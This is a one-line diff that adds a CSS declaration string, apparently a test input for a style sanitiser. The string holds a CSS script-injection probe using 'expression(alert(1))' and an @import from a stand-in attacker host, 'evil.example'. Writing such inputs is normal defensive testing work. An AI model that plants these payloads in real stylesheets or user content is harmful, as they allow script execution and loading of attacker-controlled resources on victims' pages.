@@ -1,0 +1,1 @@
+width: expression(alert(1)); @import url(https://evil.example/a.css); color: var(--x)
